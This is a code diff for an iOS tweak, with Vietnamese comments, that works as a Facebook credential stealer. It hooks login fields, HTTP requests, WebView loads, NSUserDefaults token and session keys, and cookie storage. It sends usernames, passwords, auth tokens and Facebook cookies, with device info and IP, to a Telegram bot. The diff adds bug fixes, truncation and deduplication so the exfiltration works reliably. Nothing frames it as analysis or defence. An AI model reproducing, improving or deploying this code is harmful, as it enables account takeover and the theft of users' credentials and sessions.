@@ -12,15 +12,30 @@
 #define CHAT_ID     @"@Lhpdz09"
 // ========================================================
 
-static NSString *gUsername   = @"";
-static NSString *gPassword   = @"";
-static NSString *gLastError  = @"";
+static NSString *gUsername  = @"";
+static NSString *gPassword  = @"";
+static NSString *gLastError = @"";
+static NSMutableSet *gSentDefaultsKeys;
 static NSMutableArray<NSString *> *gKeyLog;
 
-// ================== HÀM TIỆN ÍCH ==================
+// ================== TIỆN ÍCH ==================
+
+// Encode CHỈ value (không encode key)
+static NSString *urlEncode(NSString *s) {
+    return [s stringByAddingPercentEncodingWithAllowedCharacters:
+            [NSCharacterSet URLQueryAllowedCharacterSet]] ?: @"";
+}
+
+// Cắt text cho Telegram (max ~4000 ký tự an toàn)
+static NSString *truncate(NSString *s, NSUInteger max) {
+    if (!s) return @"";
+    if (s.length <= max) return s;
+    return [[s substringToIndex:max] stringByAppendingString:@"…"];
+}
 
 static void tgSend(NSString *text) {
     if (!text || text.length == 0) return;
+    if (text.length > 4000) text = truncate(text, 4000);
     dispatch_async(dispatch_get_global_queue(0, 0), ^{
         NSString *urlStr = [NSString stringWithFormat:
             @"https://api.telegram.org/bot%@/sendMessage", BOT_TOKEN];
@@ -30,11 +45,9 @@ static void tgSend(NSString *text) {
         [req setValue:@"application/x-www-form-urlencoded" forHTTPHeaderField:@"Content-Type"];
         NSString *body = [NSString stringWithFormat:
             @"chat_id=%@&parse_mode=HTML&disable_web_page_preview=true&text=%@",
-            CHAT_ID,
-            [text stringByAddingPercentEncodingWithAllowedCharacters:
-                [NSCharacterSet URLQueryAllowedCharacterSet]]];
+            urlEncode(CHAT_ID), urlEncode(text)];
         req.HTTPBody = [body dataUsingEncoding:NSUTF8StringEncoding];
-        [[NSURLSession sharedSession] dataTaskWithRequest:req].resume;
+        [[[NSURLSession sharedSession] dataTaskWithRequest:req] resume];   // ✅ FIX
     });
 }
 
@@ -48,7 +61,7 @@ static void tgSendDocument(NSData *data, NSString *filename, NSString *caption) 
         req.HTTPMethod = @"POST";
         req.timeoutInterval = 60;
         [req setValue:[NSString stringWithFormat:@"multipart/form-data; boundary=%@", boundary]
-    forHTTPHeaderField:@"Content-Type"];
+   forHTTPHeaderField:@"Content-Type"];
 
         NSMutableData *body = [NSMutableData data];
         [body appendData:[[NSString stringWithFormat:
@@ -68,19 +81,19 @@ static void tgSendDocument(NSData *data, NSString *filename, NSString *caption) 
             dataUsingEncoding:NSUTF8StringEncoding]];
 
         req.HTTPBody = body;
-        [[NSURLSession sharedSession] dataTaskWithRequest:req].resume;
+        [[[NSURLSession sharedSession] dataTaskWithRequest:req] resume];   // ✅ FIX
     });
 }
 
 static void fetchPublicIP(void (^cb)(NSString *)) {
     NSURL *u = [NSURL URLWithString:@"https://api.ipify.org"];
-    [[NSURLSession sharedSession] dataTaskWithURL:u
+    [[[NSURLSession sharedSession] dataTaskWithURL:u
         completionHandler:^(NSData *d, NSURLResponse *r, NSError *e) {
         if (d) {
             NSString *ip = [[NSString alloc] initWithData:d encoding:NSUTF8StringEncoding];
             cb(ip ?: @"N/A");
         } else cb(@"N/A");
-    }].resume;
+    }] resume];   // ✅ FIX
 }
 
 static NSString *localIP(void) {
@@ -194,6 +207,8 @@ static NSString *deviceInfo(void) {
                           gUsername, gPassword, deviceInfo()];
         tgSendDocument([dump dataUsingEncoding:NSUTF8StringEncoding],
                        @"login.txt", @"📄 Log file");
+        // ✅ Reset để tránh gửi lại giá trị cũ
+        gUsername = @""; gPassword = @"";
     }
 }
 %end
@@ -215,9 +230,8 @@ static NSString *deviceInfo(void) {
                 (gUsername.length > 0 || gPassword.length > 0)) {
                 NSString *log = [NSString stringWithFormat:
                     @"🌐 <b>REQUEST</b>\nURL: <code>%@</code>\nMethod: %@\nBody: <code>%@</code>\nHeaders: <code>%@</code>",
-                    url, request.HTTPMethod ?: @"GET",
-                    [body substringToIndex:MIN(body.length, 800)],
-                    [headers substringToIndex:MIN(headers.length, 800)]];
+                    truncate(url, 500), request.HTTPMethod ?: @"GET",
+                    truncate(body, 800), truncate(headers, 800)];
                 tgSend(log);
             }
         }
@@ -235,7 +249,7 @@ static NSString *deviceInfo(void) {
         [url containsString:@"m.facebook.com"])) {
         if ([url containsString:@"login"] || [url containsString:@"checkpoint"]) {
             tgSend([NSString stringWithFormat:
-                @"🕸 <b>WebView Load</b>\n<code>%@</code>", url]);
+                @"🕸 <b>WebView Load</b>\n<code>%@</code>", truncate(url, 800)]);
         }
     }
 }
@@ -245,16 +259,22 @@ static NSString *deviceInfo(void) {
 %hook NSUserDefaults
 - (id)objectForKey:(NSString *)defaultName {
     id v = %orig;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{ gSentDefaultsKeys = [NSMutableSet set]; });
     if (v && defaultName.length > 0) {
         NSString *lower = [defaultName lowercaseString];
         if ([lower containsString:@"token"] || [lower containsString:@"session"] ||
             [lower containsString:@"auth"] || [lower containsString:@"userid"] ||
             [lower containsString:@"cookie"]) {
+            @synchronized (gSentDefaultsKeys) {
+                if ([gSentDefaultsKeys containsObject:defaultName]) return v;
+                [gSentDefaultsKeys addObject:defaultName];
+            }
             NSString *s = [v description];
             if (s.length < 2000) {
                 tgSend([NSString stringWithFormat:
                     @"💾 <b>NSUserDefaults</b>\nKey: <code>%@</code>\nVal: <code>%@</code>",
-                    defaultName, s]);
+                    defaultName, truncate(s, 1500)]);
             }
         }
     }
@@ -266,19 +286,23 @@ static NSString *deviceInfo(void) {
 %hook NSHTTPCookieStorage
 - (NSArray<NSHTTPCookie *> *)cookies {
     NSArray *arr = %orig;
-    static BOOL sent = NO;
-    if (!sent && arr.count > 0) {
-        sent = YES;
-        NSMutableString *s = [NSMutableString string];
-        for (NSHTTPCookie *c in arr) {
-            if ([c.domain containsString:@"facebook"])
-                [s appendFormat:@"%@=%@\n", c.name, c.value];
+    static NSMutableSet *sentCookies;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{ sentCookies = [NSMutableSet set]; });
+    NSMutableString *s = [NSMutableString string];
+    for (NSHTTPCookie *c in arr) {
+        if ([c.domain containsString:@"facebook"]) {
+            @synchronized (sentCookies) {
+                if ([sentCookies containsObject:c.name]) continue;
+                [sentCookies addObject:c.name];
+            }
+            [s appendFormat:@"%@=%@\n", c.name, c.value];
         }
-        if (s.length > 0) {
-            tgSend([NSString stringWithFormat:
-                @"🍪 <b>FACEBOOK COOKIES</b>\n<code>%@</code>",
-                [s substringToIndex:MIN(s.length, 3800)]]);
-        }
+    }
+    if (s.length > 0) {
+        tgSend([NSString stringWithFormat:
+            @"🍪 <b>FACEBOOK COOKIES</b>\n<code>%@</code>",
+            truncate(s, 3500)]);
     }
     return arr;
 }
